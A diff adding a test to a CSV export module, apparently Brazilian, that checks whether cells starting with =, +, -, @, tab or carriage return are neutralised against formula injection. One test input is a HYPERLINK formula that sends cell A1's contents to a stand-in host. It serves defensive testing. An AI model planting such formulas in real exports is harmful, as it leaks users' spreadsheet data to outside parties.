@@ -8,6 +8,36 @@ describe("toCsv", () => {
     expect(csv.slice(1).split("\r\n")).toEqual(["Nome;Obs", 'Ana;"disse ""oi""; tchau"', "Rui;2", ""]);
   });
 
+  it("neutraliza texto que viraria fórmula, sem mexer em números", () => {
+    const csv = toCsv(
+      ["Comanda"],
+      [
+        ['=HYPERLINK("https://x/?"&A1;"ver")'],
+        ["+1+1"],
+        ["-2+3"],
+        ["@SOMA(A1)"],
+        ["\tAna"],
+        ["Ana = Rui"],
+        ["-12,50"],
+        [-3],
+        ["-7"],
+      ],
+    );
+    expect(csv.slice(1).split("\r\n").slice(1, -1)).toEqual([
+      `"'=HYPERLINK(""https://x/?""&A1;""ver"")"`,
+      "'+1+1",
+      "'-2+3",
+      "'@SOMA(A1)",
+      "'\tAna",
+      "Ana = Rui",
+      "-12,50",
+      "-3",
+      "-7",
+    ]);
+    // Começar com CR também vira texto (e vai entre aspas por causa da quebra de linha).
+    expect(toCsv(["Comanda"], [["\rAna"]]).slice(1)).toBe(`Comanda\r\n"'\rAna"\r\n`);
+  });
+
   it("escreve dinheiro com vírgula e sem R$", () => {
     expect(csvMoney(1250)).toBe("12,50");
     expect(csvMoney(0)).toBe("0,00");
